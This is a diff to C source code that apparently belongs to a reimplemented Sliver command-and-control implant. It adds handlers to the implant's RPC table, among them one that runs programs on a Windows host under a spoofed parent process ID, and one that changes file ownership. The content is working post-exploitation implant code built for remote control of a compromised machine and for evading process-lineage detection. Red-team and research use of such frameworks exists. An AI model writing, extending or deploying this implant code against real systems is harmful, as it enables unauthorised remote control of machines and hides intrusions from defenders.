@@ -1015,6 +1015,70 @@ static int handle_service_remove(const sliver_envelope_t *req, sliver_buf_t *out
   return sliver_empty_response_encode(out, NULL);
 }
 
+/* --- P2: execute -o (PPID spoofing) / chown ----------------------------- */
+static int handle_execute_windows(const sliver_envelope_t *req, sliver_buf_t *out) {
+  char path[1024];
+  static char args[SLIVER_EXECW_MAX_ARGS][SLIVER_EXECW_ARG_MAX];
+  const char *argv[SLIVER_EXECW_MAX_ARGS];
+  size_t argc = 0;
+  int capture = 0;
+  uint32_t ppid = 0;
+  sliver_buf_t so;
+  sliver_buf_t se;
+  uint32_t pid = 0;
+  uint32_t status = 0;
+  size_t i;
+  int rc;
+
+  if (sliver_execute_windows_req_decode(req->data, req->data_len, path, sizeof(path), args,
+                                        SLIVER_EXECW_MAX_ARGS, &argc, &capture, &ppid) != 0) {
+    return sliver_execute_encode(out, 0, NULL, 0, NULL, 0, 0, "execute: missing path");
+  }
+  for (i = 0; i < argc; ++i) {
+    argv[i] = args[i];
+  }
+  sliver_buf_init(&so);
+  sliver_buf_init(&se);
+  /* Always capture: the non-capturing spawn path has no std handles to inherit
+   * and CreateProcess fails outright (status=1). `execute -o` blocks until the
+   * child exits, capped at 60 s inside sliver_proc_exec. */
+  (void)capture;
+  capture = 1;
+  LOG_DEBUG("execute-windows: %s (args %u, ppid %u)", path, (unsigned)argc, (unsigned)ppid);
+  rc = sliver_proc_exec(path, argv, argc, capture, &so, &se, &pid, &status, ppid, NULL, 0);
+  if (rc != 0) {
+    sliver_buf_free(&so);
+    sliver_buf_free(&se);
+    return sliver_execute_encode(out, 0, NULL, 0, NULL, 0, 0,
+                                 "execute: cannot start the process");
+  }
+  rc = sliver_execute_encode(out, status, so.data, so.len, se.data, se.len, pid, NULL);
+  sliver_buf_free(&so);
+  sliver_buf_free(&se);
+  return rc;
+}
+
+static int handle_chown(const sliver_envelope_t *req, sliver_buf_t *out) {
+  char path[1024];
+  char uid[256];
+  char gid[256];
+  int recursive = 0;
+  if (sliver_chown_req_decode(req->data, req->data_len, path, sizeof(path), uid, sizeof(uid), gid,
+                              sizeof(gid), &recursive) != 0) {
+    return sliver_chown_encode(out, NULL, "chown: missing path");
+  }
+  if (recursive) {
+    return sliver_chown_encode(out, path, "chown: recursive is not supported yet");
+  }
+  if (sliver_chown(path, uid, gid) != 0) {
+    char msg[160];
+    (void)snprintf(msg, sizeof(msg), "chown: cannot change the owner/group (win32/errno %lu)",
+                   sliver_chown_last_error);
+    return sliver_chown_encode(out, path, msg);
+  }
+  return sliver_chown_encode(out, path, NULL);
+}
+
 /* --- memfiles: explicit refusal ----------------------------------------- */
 /* memfiles are a Linux memfd feature in the reference implant (memfd_create +
  * /proc/<pid>/fd); the Windows reference has no handler at all. Rather than
@@ -1391,6 +1455,8 @@ static const rpc_entry_t g_handlers[] = {
     {SLIVER_MSG_STOP_SERVICE_REQ, SLIVER_MSG_STOP_SERVICE, handle_service_stop},
     {SLIVER_MSG_REMOVE_SERVICE_REQ, SLIVER_MSG_REMOVE_SERVICE, handle_service_remove},
     {SLIVER_MSG_KILL_SESSION_REQ, 0, handle_kill_session},
+    {SLIVER_MSG_EXECUTE_WINDOWS_REQ, SLIVER_MSG_EXECUTE_WINDOWS, handle_execute_windows},
+    {SLIVER_MSG_CHOWN_REQ, SLIVER_MSG_CHOWN, handle_chown},
     {SLIVER_MSG_MEMFILES_LIST_REQ, SLIVER_MSG_LS, handle_memfiles_unsupported},
     {SLIVER_MSG_MEMFILES_ADD_REQ, SLIVER_MSG_MEMFILES_ADD, handle_memfiles_unsupported},
     {SLIVER_MSG_MEMFILES_RM_REQ, SLIVER_MSG_MEMFILES_RM, handle_memfiles_unsupported},
